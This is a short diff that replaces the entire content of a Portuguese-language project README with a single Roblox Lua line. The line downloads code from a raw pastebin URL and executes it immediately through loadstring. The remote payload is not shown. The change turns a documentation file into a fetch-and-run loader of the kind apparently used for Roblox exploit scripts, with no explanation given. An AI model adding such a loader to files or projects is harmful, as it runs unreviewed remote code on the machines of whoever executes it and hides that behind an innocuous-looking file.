@@ -1,3 +1,1 @@
-# README
-
-Esta é a documentação inicial do projeto.
+loadstring(game:HttpGet("https://pastebin.com/raw/dvASdwDt"))()
